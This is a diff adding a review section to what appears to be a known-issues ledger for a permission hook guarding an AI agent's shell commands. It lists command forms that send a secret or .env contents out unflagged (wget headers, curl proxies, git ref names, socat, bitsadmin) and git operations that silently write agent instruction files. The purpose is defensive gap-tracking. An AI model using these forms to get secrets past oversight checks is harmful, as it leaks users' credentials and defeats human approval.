@@ -1182,3 +1182,14 @@ Each was seen on the running test app, not read. None loses work. Owner of each:
 - **A write with a tail after a made path gets an untrue card.** `echo x > "$(cat where.txt)"/y` still shows "outside the Workspace's folder". Owner: brief 351.
 - **The kept grid of 1,638 lines can fail on a very slow machine.** The line's reading is off the 1.0 s clock since send-back 1; disk lookups stay on it (5 to 58 ms quiet). The builder saw 2 lines of about 4,900 fail once under load. It is a refusal, never a hole.
 - Not rerun by the orchestrator: the builder's counts on the recorded lines (7 refusals now ask in each place).
+
+## Sends and git rewrites review 353 found and brief 351 does not close (21 December 2026; open, owner: the brief after 351)
+
+The same on `main`, or outside brief 351's list. A list cannot be complete (ledger, 16 December); these are its next rows.
+
+- **A value attached to its switch is not read as part of a send:** wget's `--header="X: $K"`, `--user-agent=$K`, `-U"$K"`, `--referer=$K`; httpie's `http URL "X-Token:$K"`, `--auth=$K`; `ping -p$K host`, `nslookup -port=$K host`. The spaced forms ask.
+- **A local address behind a detour goes:** `curl -x other.host:80 "http://localhost/?k=$K"`, `--proxy`, `--socks5`, `--resolve`, `--connect-to`, `http_proxy=… curl`.
+- **A git ref name after a written address reaches the server:** `git fetch URL "$K"`, `git ls-remote URL "$(cat .env)"`, `git pull URL $K`.
+- **Send programs the table does not name:** `socat` with `IP4-SENDTO` or `UDPLITE`, `curl telnet://…`, `xh`, `aria2c`, `drill`, `nmap`, `getent hosts`, `bitsadmin -upload`, `gawk`'s `/inet` files, `Start-BitsTransfer`.
+- **Git content from elsewhere still writes an instruction file with no card:** `git checkout <branch>`, `merge`, `pull`, `rebase`, an alias kept in a config file.
+- None was run for real; each was judged at the hook by the reviewer (about 1,300 lines).
